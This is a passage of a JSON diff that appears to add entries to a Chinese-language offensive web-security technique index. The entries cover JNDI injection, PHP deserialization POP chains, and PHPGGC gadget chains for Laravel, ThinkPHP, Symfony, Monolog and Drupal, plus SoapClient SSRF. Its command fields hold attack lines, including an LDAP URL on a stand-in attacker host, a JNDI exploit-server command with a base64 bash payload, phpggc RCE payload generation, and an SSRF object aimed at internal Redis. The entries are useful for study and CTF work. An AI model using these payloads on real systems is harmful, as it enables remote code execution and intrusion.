+  "summary": "应用把可控字符串交给 InitialContext.lookup 或 JdbcRowSetImpl 等 JNDI 调用，会向攻击者 LDAP/RMI 服务器发起请求。旧 JDK 可远程加载 Factory 类；8u121（RMI）/8u191（LDAP）后 trustURLCodebase 默认关闭，需改用本地工厂/gadget 或序列化数据。",
+  "keywords": [
+   "JNDI",
+   "LDAP",
+   "RMI",
+   "InitialContext.lookup",
+   "JdbcRowSetImpl",
+   "trustURLCodebase",
+   "Java 反序列化",
+   "Log4Shell",
+   "Fastjson",
+   "反序列化",
+   "JNDI注入"
+  ],
+  "fingerprints": [
+   "参数/字段中出现 ldap:// 或 rmi://",
+   "代码调用 InitialContext.lookup / JdbcRowSetImpl",
+   "报错含 JNDI、NamingException、com.sun.jndi",
+   "目标 JDK 版本较旧或被绕过低版本限制"
+  ],
+  "excerpt": "入口：lookup()、JdbcRowSetImpl.setDataSourceName + setAutoCommit(true)、Log4j ${jndi:ldap://...} 等。起 LDAP/RMI 服务；旧 JDK 用 Reference + 远程 codebase；新 JDK 改本地工厂（如 Tomcat BeanFactory+ELProcessor）或序列化数据/本地 gadget。JDK 8u191+ LDAP、8u121+ RMI 默认禁远程类加载。",
+  "commands": [
+   "ldap://attacker:1389/Exploit",
+   "java -jar JNDI-Injection-Exploit-1.0-SNAPSHOT-all.jar -C \"bash -c {echo,<b64>}|{base64,-d}|bash\" -A attacker"
+  ],
+  "category": "web",
+  "tags": [
+   "java",
+   "deserialization",
+   "gadget-chain",
+   "jndi",
+   "ldap",
+   "rmi"
+  ],
+  "source": "https://github.com/welk1n/JNDI-Injection-Exploit",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "JNDI-Injection-Exploit",
+    "url": "https://github.com/welk1n/JNDI-Injection-Exploit"
+   },
+   {
+    "title": "OWASP Log4Shell",
+    "url": "https://owasp.org/www-community/attacks/Log4Shell"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-magic-method-trigger-map",
+  "title": "PHP 反序列化魔术方法触发点与 POP 链构图",
+  "summary": "PHP POP 链由魔术方法的调用时机驱动：__wakeup 在 unserialize 时、__destruct 在对象销毁/脚本结束时、__toString 在字符串化时、__call 在调用不存在方法时、__get/__set 在读写不可见属性时、__invoke 在对象当函数用时。先画触发→sink 图再拼属性。",
+  "keywords": [
+   "PHP 反序列化",
+   "魔术方法",
+   "__wakeup",
+   "__destruct",
+   "__toString",
+   "__call",
+   "__get",
+   "__set",
+   "__invoke",
+   "POP链",
+   "gadget",
+   "unserialize",
+   "sink",
+   "对象注入"
+  ],
+  "fingerprints": [
+   "类中定义魔术方法且属性可控",
+   "unserialize 输入可控",
+   "魔术方法内部调用 eval/system/file_put_contents/include/call_user_func 等 sink",
+   "对象销毁、字符串拼接、读取属性、调用未知方法被应用触发"
+  ],
+  "excerpt": "枚举类中的魔术方法→找其内部调用的 sink 或可再触发的方法→反向找会触发该魔术方法的类与属性→控制 public/protected/private 属性及对象引用。__wakeup/__destruct 常作入口，__toString 可作中继，__call 可接 call_user_func；用源码调用图验证。",
+  "commands": [
+   "grep -REn \"function __(destruct|wakeup|toString|call|get|set|invoke)\" .",
+   "php -r 'class T{public $a=\"id\"; function __destruct(){system($this->a);}} echo serialize(new T());'"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "gadget-chain",
+   "magic-method",
+   "pop-chain"
+  ],
+  "source": "https://www.php.net/manual/en/language.oop5.magic.php",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHP Magic Methods",
+    "url": "https://www.php.net/manual/en/language.oop5.magic.php"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-wakeup-bypass",
+  "title": "PHP 反序列化 __wakeup 绕过：属性数不匹配（CVE-2016-7124）",
+  "summary": "CVE-2016-7124：PHP 5<5.6.25、7<7.0.10 中，序列化串声明的对象属性数大于实际属性数时，unserialize 会跳过 __wakeup；更高版本该技巧失效，需改走 __destruct/__toString、对象引用或异常处理等路线。",
+  "keywords": [
+   "PHP 反序列化",
+   "__wakeup",
+   "CVE-2016-7124",
+   "属性数不匹配",
+   "unserialize",
+   "绕过",
+   "PHP 5.6.25",
+   "PHP 7.0.10",
+   "__destruct",
+   "POP链"
+  ],
+  "fingerprints": [
+   "类中 __wakeup 做校验/exit/赋值重置",
+   "错误信息或 phpin 显示旧 PHP 版本",
+   "序列化串 O:<len>:\"Class\":N:{...} 的 N 可手工改大",
+   "目标仍存在 __destruct 等可利用 sink"
+  ],
+  "excerpt": "把 O:4:\"Test\":1:{...} 的 1 改为 2 并确保解析继续，可跳过旧版 __wakeup；仅影响 PHP5<5.6.25、PHP7<7.0.10。新版本改找 __destruct、__toString，或利用属性引用/重复键/异常让 __wakeup 的校验失效；本地 php -r 先验证能否反序列化。",
+  "commands": [
+   "php -r 'var_dump(unserialize(\"O:4:\\\"Test\\\":2:{s:1:\\\"a\\\";s:1:\\\"x\\\";}\"));'",
+   "php -v | head -2"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "wakeup",
+   "cve-2016-7124",
+   "bypass"
+  ],
+  "source": "https://www.php.net/manual/en/function.unserialize.php",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHP unserialize",
+    "url": "https://www.php.net/manual/en/function.unserialize.php"
+   },
+   {
+    "title": "CVE-2016-7124",
+    "url": "https://nvd.nist.gov/vuln/detail/CVE-2016-7124"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-string-escape-length",
+  "title": "PHP 序列化字符串逃逸：变长替换与长度字段错位",
+  "summary": "当过滤/替换函数（str_replace、preg_replace 等）对序列化串做变长修改时，s:长度 与实际字节数错位，可造成字符串逃逸并让后续内容变成新属性或对象。关键是把替换后长度变化算准，并在本地用 unserialize 校验。",
+  "keywords": [
+   "PHP 反序列化",
+   "字符串逃逸",
+   "str_replace",
+   "preg_replace",
+   "长度字段",
+   "s:长度",
+   "序列化过滤",
+   "unserialize",
+   "POP链",
+   "对象注入"
+  ],
+  "fingerprints": [
+   "serialize 数据经过 str_replace/preg_replace/过滤",
+   "替换前后字符串长度不等",
+   "过滤只删关键字或把短词变长",
+   "替换后 s:长度 与实际值不一致仍能解析"
+  ],
+  "excerpt": "若过滤将短词替换为长词（或删掉关键字），则输入的短串会膨胀，改变后续 s:len 边界；构造时先规划替换后的整串，让多出的字节成为下一个属性的键/值，再补齐包裹。用 php -r 本地执行 filter + unserialize 验证；常见于先过滤关键字再 unserialize 的 CTF 写法。",
+  "commands": [
+   "php -r '$s=\"O:4:\\\"Test\\\":1:{s:4:\\\"a\\\";s:1:\\\"x\\\";}\"; echo str_replace(\"x\",\"yy\",$s);'",
+   "php -r 'var_dump(unserialize($filtered));'"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "string-escape",
+   "filter-bypass",
+   "pop-chain"
+  ],
+  "source": "https://www.php.net/manual/en/function.unserialize.php",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHP unserialize",
+    "url": "https://www.php.net/manual/en/function.unserialize.php"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-property-syntax-references",
+  "title": "PHP 序列化属性编码、引用与可见性技巧",
+  "summary": "PHP 对象属性名受可见性影响：public 为 s:name，protected 为 \\0*\\0name，private 为 \\0Class\\0name，长度必须按字节计算。还可用重复属性、引用 R:/对象引用 r: 改写 __wakeup 校验，或让两个属性指向同一对象/值。",
+  "keywords": [
+   "PHP 反序列化",
+   "属性可见性",
+   "protected",
+   "private",
+   "\\0*\\0",
+   "属性名编码",
+   "引用",
+   "R:",
+   "r:",
+   "serialize",
+   "unserialize",
+   "PHP 7.1",
+   "对象注入"
+  ],
+  "fingerprints": [
+   "输入为 base64/URL 编码且含 \\0 字节",
+   "类有 protected/private 属性需手写序列化串",
+   "过滤器检查属性值但引用可绕过",
+   "PHP 7.1+ 对属性可见性前缀较宽松"
+  ],
+  "excerpt": "手写串时按可见性拼属性名：protected 为 \\0*\\0name，private 为 \\0Class\\0name（长度含类名）；用 base64 传递以防不可见字节丢失。PHP 7.1+ 对可见性前缀较宽松。引用 R:n 可让 __wakeup 修改的值和另一个属性共享内存；r:n 复用对象，常用来让 wakeup 校验失效。",
+  "commands": [
+   "php -r 'class T{protected $a=\"x\"; private $b=\"y\";} echo base64_encode(serialize(new T()));'",
+   "echo \"<base64>\" | base64 -d | xxd | head"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "serialization-format",
+   "reference",
+   "property"
+  ],
+  "source": "https://www.php.net/manual/en/function.serialize.php",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHP serialize",
+    "url": "https://www.php.net/manual/en/function.serialize.php"
+   },
+   {
+    "title": "PHP 属性可见性",
+    "url": "https://www.php.net/manual/en/language.oop5.visibility.php"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-serializable-custom",
+  "title": "PHP 反序列化 C: 格式与 Serializable / __serialize",
+  "summary": "类实现 Serializable 或定义 __serialize/__unserialize 时，序列化格式可由类自定义；C:len:\"Class\":data_len:{raw} 会调用类自己的自定义反序列化逻辑，payload 需按该类实现构造；若其内部再 unserialize/eval，可成为二次注入入口。",
+  "keywords": [
+   "PHP 反序列化",
+   "Serializable",
+   "C:格式",
+   "__serialize",
+   "__unserialize",
+   "自定义序列化",
+   "unserialize",
+   "PHP 7.4",
+   "PHP 8.1",
+   "对象注入"
+  ],
+  "fingerprints": [
+   "序列化串以 C: 开头",
+   "类 implements Serializable 或定义 __serialize/__unserialize",
+   "自定义反序列化内部再 unserialize/eval",
+   "普通 O: payload 被过滤但 C: 可进入"
+  ],
+  "excerpt": "实现 Serializable 的类使用 C:<类名长度>:\"Class\":<数据长度>:{data}；unserialize 时调用其自定义解析方法，数据由类实现解释，不等同于普通 O: 对象格式。PHP 7.4+ 还需留意 __serialize/__unserialize。构造前先读类源码，payload 必须匹配其解析逻辑；可组合二次 unserialize/eval。",
+  "commands": [
+   "php -r 'class X implements Serializable{public function serialize(){return \"data\";} public function unserialize($d){var_dump($d);}} echo serialize(new X());'",
+   "php -r 'var_dump(unserialize(\"C:1:\\\"X\\\":4:{data}\"));'"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "serializable",
+   "c-format",
+   "custom-serialization"
+  ],
+  "source": "https://www.php.net/manual/en/class.serializable.php",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHP Serializable",
+    "url": "https://www.php.net/manual/en/class.serializable.php"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-phpggc",
+  "title": "PHPGGC：PHP 反序列化链生成器与框架链索引",
+  "summary": "PHPGGC 是 PHP 版 ysoserial，内置 Laravel、Symfony、Monolog、Drupal7、Guzzle、Yii、WordPress、Magento 等框架的 unserialize gadget 链，可按框架/版本生成函数调用或 PHP 代码执行 payload，并支持 phar/base64/urlencode 包装。",
+  "keywords": [
+   "PHPGGC",
+   "phpggc",
+   "PHP 反序列化",
+   "gadget chain",
+   "Laravel",
+   "Symfony",
+   "Monolog",
+   "Drupal7",
+   "Guzzle",
+   "Yii",
+   "WordPress",
+   "unserialize",
+   "payload 生成"
+  ],
+  "fingerprints": [
+   "目标用 PHP 框架/第三方库且存在 unserialize 入口",
+   "未知源码，需要快速尝试已知链",
+   "composer.lock/vendor 目录能暴露版本",
+   "响应或报错含框架类名（如 Illuminate、Symfony）"
+  ],
+  "excerpt": "用法：./phpggc -l 列全部；./phpggc -l laravel 等过滤；./phpggc Laravel/RCE... system id 生成；-b base64、-u urlencode、-p phar 包装。先由版本选链（phpggc -l 中 VERSION），再投递到 unserialize/cookie/参数/phar 触发点；不同版本链不通用。",
+  "commands": [
+   "./phpggc -l",
+   "./phpggc Laravel/RCE15 system id"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "gadget-chain",
+   "phpggc",
+   "framework"
+  ],
+  "source": "https://github.com/ambionics/phpggc",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHPGGC",
+    "url": "https://github.com/ambionics/phpggc"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-laravel",
+  "title": "PHP 反序列化：Laravel 框架 gadget 链",
+  "summary": "Laravel 的反序列化链多由 __destruct/__toString 进入，借助 Illuminate 组件与 Faker 等依赖的属性/魔术方法构造调用链；PHPGGC 收录 Laravel/RCE1+ 多条版本链，必须按 Laravel 版本选。",
+  "keywords": [
+   "Laravel",
+   "PHP 反序列化",
+   "Illuminate",
+   "RCE",
+   "phpggc",
+   "__destruct",
+   "__toString",
+   "PendingBroadcast",
+   "gadget chain",
+   "unserialize"
+  ],
+  "fingerprints": [
+   "路径/报错含 Illuminate\\ 或 laravel",
+   "composer.lock 显示 laravel/framework 版本",
+   "unserialize 入口可控，且存在 Laravel 项目依赖",
+   "phpggc -l laravel 有匹配版本的链"
+  ],
+  "excerpt": "先定位 Laravel 版本（composer.lock、错误栈、特征路由/ cookie）；执行 ./phpggc -l laravel 查可用链，再用 ./phpggc Laravel/RCE... system id 生成。Laravel 链常以 __destruct 为入口、经过 Illuminate 的 Dispatcher/PendingBroadcast 等类；若目标禁类/限制 allowed_classes 需换链或改属性。",
+  "commands": [
+   "./phpggc -l laravel",
+   "./phpggc Laravel/RCE1 system id"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "gadget-chain",
+   "laravel"
+  ],
+  "source": "https://github.com/ambionics/phpggc",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHPGGC",
+    "url": "https://github.com/ambionics/phpggc"
+   },
+   {
+    "title": "Laravel",
+    "url": "https://laravel.com/"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-thinkphp",
+  "title": "PHP 反序列化：ThinkPHP 框架 gadget 链",
+  "summary": "ThinkPHP 的 gadget 链一般从 __destruct 进入，经 think\\ 命名空间类与可控属性链触发 call_user_func/文件写入；PHPGGC 及其扩展收录 ThinkPHP/RCE1（5.1.x-5.2.x）、RCE2（5.0.24）、RCE3/4（6.0.1+）等按版本区分的链。",
+  "keywords": [
+   "ThinkPHP",
+   "PHP 反序列化",
+   "think",
+   "phpggc",
+   "RCE",
+   "__destruct",
+   "gadget chain",
+   "5.1",
+   "5.0.24",
+   "6.0.1"
+  ],
+  "fingerprints": [
+   "源码/报错含 think\\ 或 ThinkPHP 特征",
+   "版本为 5.0/5.1/5.2/6.x",
+   "控制器/路由有 index.php?s= 等 ThinkPHP 特征",
+   "存在 unserialize 或框架 session/cache 反序列化入口"
+  ],
+  "excerpt": "先判断 ThinkPHP 版本（composer、路由、错误页）；用 phpggc 或对应 fork 的 ./phpggc -l ThinkPHP，按版本选 ThinkPHP/RCE1/2/3/4。ThinkPHP 链常通过 think\\process\\pipes、think\\model 等类的 __destruct/__toString 进入 sink；无法命令执行时可试文件写入/包含。",
+  "commands": [
+   "./phpggc -l ThinkPHP",
+   "./phpggc ThinkPHP/RCE1 system id"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "gadget-chain",
+   "thinkphp"
+  ],
+  "source": "https://github.com/ambionics/phpggc",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHPGGC",
+    "url": "https://github.com/ambionics/phpggc"
+   },
+   {
+    "title": "ThinkPHP 链扩展 fork",
+    "url": "https://github.com/longofo/phpggc"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-symfony",
+  "title": "PHP 反序列化：Symfony 框架 gadget 链",
+  "summary": "Symfony 的 PHPGGC 链包括 Symfony/RCE1+ 与 FW1/FW2 文件操作链，触发点为 __destruct/__wakeup/Serializable；不同 Symfony 大版本对应不同链，需按 composer 版本选择。",
+  "keywords": [
+   "Symfony",
+   "PHP 反序列化",
+   "phpggc",
+   "RCE",
+   "FW1",
+   "FW2",
+   "__destruct",
+   "__wakeup",
+   "Serializable",
+   "gadget chain"
+  ],
+  "fingerprints": [
+   "项目含 symfony/* 依赖或 Symfony 错误页",
+   "报错栈出现 Symfony\\Component",
+   "composer.lock 可读版本",
+   "unserialize 入口可控"
+  ],
+  "excerpt": "先识别 Symfony 版本；./phpggc -l Symfony 看该版本对应 RCE/FW 链；一般 Symfony/RCE* 走 __destruct/__wakeup，FW* 为文件写。根据是否允许命令执行选 RCE 或文件写；注意目标类黑名单/available_classes。",
+  "commands": [
+   "./phpggc -l Symfony",
+   "./phpggc Symfony/RCE1 system id"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "gadget-chain",
+   "symfony"
+  ],
+  "source": "https://github.com/ambionics/phpggc",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHPGGC",
+    "url": "https://github.com/ambionics/phpggc"
+   },
+   {
+    "title": "Symfony",
+    "url": "https://symfony.com/"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-monolog",
+  "title": "PHP 反序列化：Monolog 日志库 gadget 链",
+  "summary": "Monolog 是 PHP 常见日志库，PHPGGC 的 Monolog/RCE1+ 通过 handler 的 __destruct/__toString 等魔术方法触发调用；不同 Monolog 版本（0.x/1.x/2.x）对应不同链，常作为 Laravel 等框架的传递依赖出现。",
+  "keywords": [
+   "Monolog",
+   "PHP 反序列化",
+   "phpggc",
+   "RCE",
+   "Monolog/RCE1",
+   "日志库",
+   "__destruct",
+   "__toString",
+   "gadget chain",
+   "composer"
+  ],
+  "fingerprints": [
+   "vendor/monolog 存在或 Laravel 依赖带出",
+   "报错栈含 Monolog\\Handler",
+   "composer.lock 显示 monolog/monolog 版本",
+   "可控 unserialize 输入"
+  ],
+  "excerpt": "先确认 Monolog 版本；./phpggc -l Monolog 查链，如 Monolog/RCE1/2/3；用 ./phpggc Monolog/RCE1 system id 生成并投递。Monolog 常作为传递依赖，链的可用性取决于版本及是否还带其他依赖（如 Faker、Guzzle 等），失败就换版本/链。",
+  "commands": [
+   "./phpggc -l Monolog",
+   "./phpggc Monolog/RCE1 system id"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "gadget-chain",
+   "monolog"
+  ],
+  "source": "https://github.com/ambionics/phpggc",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHPGGC",
+    "url": "https://github.com/ambionics/phpggc"
+   },
+   {
+    "title": "Monolog",
+    "url": "https://github.com/Seldaek/monolog"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-drupal",
+  "title": "PHP 反序列化：Drupal 7 与 WordPress gadget 链",
+  "summary": "PHPGGC 收录 Drupal7/RCE1、Drupal7/FD1 等链及 WordPress 相关链，触发点多为 __destruct 文件操作/调用；需确认 Drupal 7 版本、模块和类路径。",
+  "keywords": [
+   "Drupal7",
+   "WordPress",
+   "PHP 反序列化",
+   "phpggc",
+   "RCE",
+   "FD1",
+   "文件写",
+   "__destruct",
+   "gadget chain"
+  ],
+  "fingerprints": [
+   "站点响应/HTML 含 Drupal 或 WordPress 特征",
+   "版本较旧（如 Drupal 7.0.8+）",
+   "已知 vendor/模块/主题类路径",
+   "unserialize 入口可控或可写 session/cache"
+  ],
+  "excerpt": "先做框架指纹与版本确认；./phpggc -l Drupal7 / WordPress 查链；Drupal7/RCE1 常由 __destruct 触发调用链，FD1 用于文件删除；WordPress 链依赖插件/版本。若远程无回显，优先文件写/写 shell 或外带。",
+  "commands": [
+   "./phpggc -l Drupal7",
+   "./phpggc Drupal7/RCE1 system id"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "gadget-chain",
+   "drupal",
+   "wordpress"
+  ],
+  "source": "https://github.com/ambionics/phpggc",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHPGGC",
+    "url": "https://github.com/ambionics/phpggc"
+   }
+  ]
+ },
+ {
+  "id": "tech:php-deser-soapclient",
+  "title": "PHP 反序列化 SoapClient：__call 触发 SSRF/CRLF",
+  "summary": "PHP 内置 SoapClient 的 __call 可发起 SOAP/HTTP 请求；当应用对反序列化得到的对象调用方法（或 POP 链调用到 SoapClient）时，可控制 location/uri/user_agent/stream_context，实现 SSRF、内网探测或 CRLF 注入。",
+  "keywords": [
+   "SoapClient",
+   "PHP 反序列化",
+   "SSRF",
+   "__call",
+   "CRLF",
+   "SOAP",
+   "user_agent",
+   "stream_context",
+   "gadget chain",
+   "内网探测"
+  ],
+  "fingerprints": [
+   "代码对反序列化对象调用任意方法",
+   "对象图含 SoapClient",
+   "可控 location/uri 或 user_agent",
+   "目标启用了 soap 扩展并允许出网"
+  ],
+  "excerpt": "payload 形如 new SoapClient(null, [\"location\"=>\"http://127.0.0.1:6379\", \"uri\"=>\"x\", \"user_agent\"=>\"...\" , \"stream_context\"=>...])，序列化后投递；应用对其调用方法时 __call 会发 HTTP 请求。可在 user_agent/header 中塞 CRLF 制造 Redis/HTTP 请求；需 soap 扩展和“对对象调用方法”的触发条件。",
+  "commands": [
+   "php -r '$c=new SoapClient(null,[\"location\"=>\"http://127.0.0.1:6379\",\"uri\"=>\"x\"]); echo base64_encode(serialize($c));'",
+   "php -m | grep -i soap"
+  ],
+  "category": "web",
+  "tags": [
+   "php",
+   "deserialization",
+   "gadget-chain",
+   "soapclient",
+   "ssrf"
+  ],
+  "source": "https://www.php.net/manual/en/class.soapclient.php",
+  "language": "zh",
+  "generated_by": "manual-curated",
+  "updated_at": "2026-12-25T14:57:20Z",
+  "sources": [
+   {
+    "title": "PHP SoapClient",
+    "url": "https://www.php.net/manual/en/class.soapclient.php"
+   }
+  ]
+ }
+]
